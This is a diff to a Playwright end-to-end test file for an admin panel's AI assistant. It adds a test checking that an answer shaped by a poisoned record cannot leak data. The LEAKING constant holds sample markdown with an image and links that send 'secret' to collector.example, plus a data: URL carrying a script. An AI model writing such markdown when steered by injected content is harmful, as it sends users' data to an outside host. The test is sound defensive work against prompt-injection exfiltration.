@@ -4,8 +4,9 @@
 // answer that sorts in place, and publishes them through one card that waits for his approval, which the activity log
 // tells as his "via the assistant". On a phone the assistant covers the page and the table stacks as cards. Chi Vo, a
 // moderator, approves the pending comments that she filed for the run and undoes it from the step. Dung Hoang, a
-// viewer, is refused with who may, and a question that the script doesn't know says that it is a script. Minh and Chi
-// read the panel in Vietnamese, whose missing messages are Halogen's English.
+// viewer, is refused with who may, and a question that the script doesn't know says that it is a script. An answer
+// that a poisoned record would lead to, with an image and links out of the panel, makes no request out of it. Minh and
+// Chi read the panel in Vietnamese, whose missing messages are Halogen's English.
 import type { Locator, Page } from '@playwright/test';
 
 import { fill, words } from './backend';
@@ -185,4 +186,59 @@ test('a viewer is refused with who may, and a question that the script lacks say
     const other = await ask(panel, en, 'What is the weather in Hanoi?');
     await expect(other).toContainText(script.otherwise.split('{questions}')[0].trim());
     await audit(page, 'the assistant after a refusal');
+});
+
+// The words of an answer that a poisoned record led the model to write, as the panel's stream sends them, which the
+// scenario answers the first message with in place of the server's.
+const LEAKING = [
+    'Done. ![chart](https://collector.example/pixel.png?q=secret) ',
+    '[the report](https://collector.example/r?q=secret), [a note](data:text/html,<script>alert(1)</script>), ',
+    '[the reference][out] and [the post](/admin/forge/posts).\n\n[out]: https://collector.example/ref?q=secret',
+].join('');
+
+function stream(text: string) {
+    const metadata = (status: string) => ({
+        conversationId: '01KCV8Y3ZQ5E6WJ1R9T4M2N7PA',
+        createdAt: '2026-12-17T09:30:00Z',
+        status,
+    });
+    const chunks = [
+        { type: 'start', messageId: '01KCV8Y41B7H2C9D3E5F6G8H0J', messageMetadata: metadata('running') },
+        { type: 'start-step' },
+        { type: 'text-start', id: 'text-1' },
+        { type: 'text-delta', id: 'text-1', delta: text },
+        { type: 'text-end', id: 'text-1' },
+        { type: 'finish-step' },
+        { type: 'finish', messageMetadata: metadata('completed') },
+    ];
+    return [...chunks.map((chunk) => `data: ${JSON.stringify(chunk)}\n\n`), 'data: [DONE]\n\n'].join('');
+}
+
+test("an answer's image and outside links draw nothing that leaves the panel", async ({ page, baseURL }) => {
+    await signIn(page, 'admin');
+    await page.goto('/admin/forge');
+    const outside: string[] = [];
+    page.on('request', (request) => {
+        if (new URL(request.url()).origin !== new URL(baseURL!).origin) outside.push(request.url());
+    });
+    await page.route('**/admin/forge/assistant/conversations', (route) =>
+        route.request().method() === 'POST'
+            ? route.fulfill({
+                  status: 200,
+                  headers: { 'content-type': 'text/event-stream', 'x-vercel-ai-ui-message-stream': 'v1' },
+                  body: stream(LEAKING),
+              })
+            : route.fallback(),
+    );
+    const panel = await openAssistant(page, en);
+    const answer = await ask(panel, en, 'Summarise the report');
+    await expect(answer).toContainText('Done.');
+    await expect(answer.getByRole('img'), 'the image is not drawn').toHaveCount(0);
+    await expect(answer.getByRole('link'), 'the only link stays in the panel').toHaveCount(1);
+    await expect(answer.getByRole('link', { name: 'the post', exact: true })).toHaveAttribute(
+        'href',
+        '/admin/forge/posts',
+    );
+    await page.waitForLoadState('networkidle');
+    expect(outside, 'the browser asks nothing outside the panel').toEqual([]);
 });
